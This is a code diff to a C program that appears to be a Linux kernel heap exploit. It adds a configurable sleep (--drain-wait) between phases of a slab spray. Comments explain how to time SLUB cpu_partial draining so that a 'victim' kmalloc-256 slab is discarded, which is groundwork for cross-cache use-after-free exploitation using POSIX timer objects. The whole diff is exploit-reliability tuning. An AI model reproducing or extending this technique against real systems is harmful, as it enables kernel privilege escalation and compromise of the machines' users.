@@ -1598,6 +1598,8 @@ struct round_cfg {
     int msf_slabs;     /* total kmalloc-256 objects to spray (32 = one slab) */
     int msf_stages;    /* spray stages spread over the RCU window */
     int msf_chunks;    /* spaced 58-object chunks to empty isolated slabs */
+    int drain_wait_ms; /* sleep between phase 2 and phase 3 so the
+                        * cpu_partial drain precedes the victim's last free */
     int groom;         /* steal+relabel pageblocks before the prefill */
     int retake;        /* diagnostic: timers allocated after the spray */
     int drain;         /* posix slabs allocated+kept before the prefill */
@@ -1912,6 +1914,13 @@ static int run_round(const struct round_cfg *cfg, int idx)
                 if (i >= 0 && i < pn)
                     timer_delete(g_prefill[i]);
         }
+        if (cfg->drain_wait_ms > 0) {
+            /* Let the 14 chunk freezes be processed first: unfreeze_partials()
+             * runs once more than cpu_partial (13) slabs are queued, and only a
+             * slab that is already off the frozen list can be discarded by the
+             * free that brings it to inuse==0. */
+            usleep((useconds_t)cfg->drain_wait_ms * 1000);
+        }
         for (int i = pn - 29; i < pn; i++)              /* phase 3 */
             timer_delete(g_prefill[i]);
         for (int i = 1; i < 29 && i < g_push_n; i++)
@@ -2109,6 +2118,7 @@ int main(int argc, char **argv)
     cfg.msf_slabs = 40;
     cfg.msf_stages = 16;
     cfg.msf_chunks = 14;
+    cfg.drain_wait_ms = 0;
     cfg.groom = 1;
     cfg.retake = 0;
     cfg.drain = 0;
@@ -2181,6 +2191,8 @@ int main(int argc, char **argv)
          * phase 3 empty and discard the victim slab" directly. */
         else if (!strcmp(argv[i], "--msf-chunks") && i + 1 < argc)
             cfg.msf_chunks = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--drain-wait") && i + 1 < argc)
+            cfg.drain_wait_ms = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--pre-pressure") && i + 1 < argc)
             cfg.pre_pressure = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--drain") && i + 1 < argc)
